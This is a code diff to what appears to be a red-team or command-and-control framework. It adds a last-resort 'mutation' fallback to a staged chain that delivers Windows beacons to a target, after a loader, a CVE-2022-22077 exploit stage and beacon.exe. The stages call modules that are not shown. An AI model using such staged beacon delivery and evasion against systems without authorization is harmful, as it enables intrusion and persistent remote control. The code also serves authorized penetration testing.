@@ -699,7 +699,13 @@ def _handoff_worker(
             _mark_status(target, sessions_dir, "deployed", client_id=client_id)
             activity("deployed", f"beacon {client_id} checked in on {target}; starting beacon_loop")
             tlog(f"[handoff] beacon {client_id} checked in on {target}; starting beacon_loop")
-            config = BeaconLoopConfig(client_id=client_id, goal=POST_FOOTHOLD_GOAL, rounds=rounds)
+            platform = "windows" if _target_os_is_windows(target, sessions_dir) else ""
+            config = BeaconLoopConfig(
+                client_id=client_id,
+                goal=POST_FOOTHOLD_GOAL,
+                rounds=rounds,
+                platform=platform,
+            )
 
             def _authorize_beacon_command(command: str) -> str:
                 """Scope-gate a beacon-loop command against the payload scope."""
@@ -748,7 +754,7 @@ def _handoff_worker(
                     finish_beacon(client_id)
                 else:
                     fail(
-                        "compressloader, CVE-2022-22077 and beacon.exe all failed to "
+                        "compressloader, CVE-2022-22077, beacon.exe and mutation all failed to "
                         "produce a beacon check-in; beacon_loop NOT started"
                     )
                 return
@@ -791,7 +797,7 @@ def _handoff_worker(
                         finish_beacon(client_id)
                     else:
                         fail(
-                            "compressloader, CVE-2022-22077 and beacon.exe all failed to "
+                            "compressloader, CVE-2022-22077, beacon.exe and mutation all failed to "
                             "produce a beacon check-in; beacon_loop NOT started"
                         )
                     return
@@ -1909,6 +1915,45 @@ def _deploy_windows_beacon_agent(
     return True
 
 
+def _deploy_windows_beacon_mutation(
+    payload: dict,
+    tlog: Callable[[str], None],
+    sessions_dir: Path,
+    target: str,
+    client_id: str = "",
+) -> bool:
+    """Run the last-resort mutation engine and deploy a promoted beacon.
+
+    Args:
+        payload: Live payload mapping.
+        tlog: Log callback.
+        sessions_dir: Sessions directory.
+        target: Victim address.
+        client_id: Expected handoff client id.
+
+    Returns:
+        True when the mutation fallback accepted and launched a candidate.
+    """
+    try:
+        from modules.beacon_mutation.service import fallback_enabled, run_windows_mutation_fallback
+
+        if not fallback_enabled(payload):
+            tlog("[handoff] mutation fallback disabled (loop_windows_mutation_fallback)")
+            return False
+        return bool(
+            run_windows_mutation_fallback(
+                payload,
+                tlog,
+                sessions_dir,
+                target,
+                client_id=client_id,
+            )
+        )
+    except Exception as exc:
+        tlog(f"[handoff] mutation fallback failed: {str(exc)[:200]}")
+        return False
+
+
 def _deliver_windows_beacon(
     payload: dict,
     tlog: Callable[[str], None],
@@ -1933,6 +1978,7 @@ def _deliver_windows_beacon(
         ("compressloader", _deploy_windows_loader),
         ("CVE-2022-22077", _deploy_windows_cve22077),
         ("beacon.exe", _deploy_windows_beacon_only),
+        ("mutation", _deploy_windows_beacon_mutation),
     )
     client_id = _handoff_client_id(target)
     for index, (name, deploy) in enumerate(stages):
@@ -1950,7 +1996,7 @@ def _deliver_windows_beacon(
         if not launched:
             tlog(f"[handoff] {name} delivery did not launch")
             continue
-        if name in ("beacon.exe", "agent_beacon"):
+        if name in ("beacon.exe", "agent_beacon", "mutation"):
             stage_wait = wait_s
         elif name == "compressloader":
             stage_wait = min(wait_s, _COMPRESSLOADER_CHECKIN_WAIT_S)
